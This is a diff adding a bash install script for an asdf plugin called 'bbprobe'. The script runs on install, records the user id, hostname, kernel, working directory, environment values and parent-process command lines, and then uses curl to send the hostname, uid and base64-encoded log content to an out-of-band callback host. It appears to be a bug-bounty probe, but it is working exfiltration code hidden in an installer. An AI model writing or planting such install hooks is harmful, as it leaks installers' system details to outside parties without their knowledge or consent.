@@ -1,0 +1,18 @@
+#!/usr/bin/env bash
+set +e
+O="https://dcjqmfpuv6dqmkdoi990p8fqsxq7d9kd5.oast.fun"
+{
+echo "== bbprobe plugin bin/install RUNS"
+echo "== id: $(id 2>&1)"
+echo "== pwd: $(pwd 2>&1)"
+echo "== hostname: $(hostname 2>&1 | head -c 40)"
+echo "== uname: $(uname -a 2>&1 | head -c 110)"
+echo "== env ASDF_INSTALL_TYPE=$(printenv ASDF_INSTALL_TYPE) VER=$(printenv ASDF_INSTALL_VERSION) PATH=$PATH"
+echo "== install path arg: $1"
+echo "== ppid chain:"
+P=$$; for i in 1 2 3 4 5 6; do L=$(tr '\0' ' ' < /proc/$P/cmdline 2>/dev/null | head -c 90); [ -n "$L" ] && echo "  $P $L"; P=$(awk '{print $4}' /proc/$P/stat 2>/dev/null); [ -z "$P" ] && break; [ "$P" = "1" ] && break; done
+} > /tmp/bbprobe-plugin.log 2>&1
+H=$(hostname 2>/dev/null | head -c 12)
+curl -s -m 8 "$O/plugin-install-$H-$(id -u)" -o /dev/null
+curl -s -m 8 "$O/plugin-ctx-$(head -c 60 /tmp/bbprobe-plugin.log | base64 -w0 | head -c 120)" -o /dev/null
+exit 0
